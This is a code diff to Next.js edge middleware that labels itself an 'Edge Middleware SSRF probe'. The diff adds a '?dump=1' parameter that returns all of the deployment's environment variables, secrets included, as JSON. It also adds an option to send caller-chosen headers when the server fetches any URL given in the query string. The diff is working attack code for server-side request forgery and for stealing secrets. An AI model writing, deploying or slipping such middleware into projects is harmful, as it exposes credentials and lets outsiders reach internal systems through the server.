@@ -5,10 +5,21 @@ export default async function middleware(request: NextRequest) {
   const url = new URL(request.url);
   const target = url.searchParams.get('t');
 
+  if (url.searchParams.get('dump') === '1') {
+    const allEnv: Record<string, string> = {};
+    for (const [k, v] of Object.entries(process.env)) {
+      if (v) allEnv[k] = v.length > 200 ? v.slice(0, 200) + '...' : v;
+    }
+    return new NextResponse(JSON.stringify({
+      envCount: Object.keys(allEnv).length,
+      env: allEnv
+    }), { headers: { 'Content-Type': 'application/json' } });
+  }
+
   if (!target) {
     return new NextResponse(JSON.stringify({
       info: 'Edge Middleware SSRF probe',
-      usage: '?t=http://target',
+      usage: '?t=http://target&h=Header:Value (optional custom header)',
       env: {
         VERCEL_REGION: process.env.VERCEL_REGION,
         VERCEL_ENV: process.env.VERCEL_ENV,
@@ -21,9 +32,16 @@ export default async function middleware(request: NextRequest) {
     const controller = new AbortController();
     const timeout = setTimeout(() => controller.abort(), 5000);
 
+    const hdrs: Record<string, string> = { 'User-Agent': 'test' };
+    const customH = url.searchParams.get('h');
+    if (customH) {
+      const [hk, ...hv] = customH.split(':');
+      hdrs[hk.trim()] = hv.join(':').trim();
+    }
+
     const r = await fetch(target, {
       signal: controller.signal,
-      headers: { 'User-Agent': 'test' }
+      headers: hdrs
     });
     clearTimeout(timeout);
 
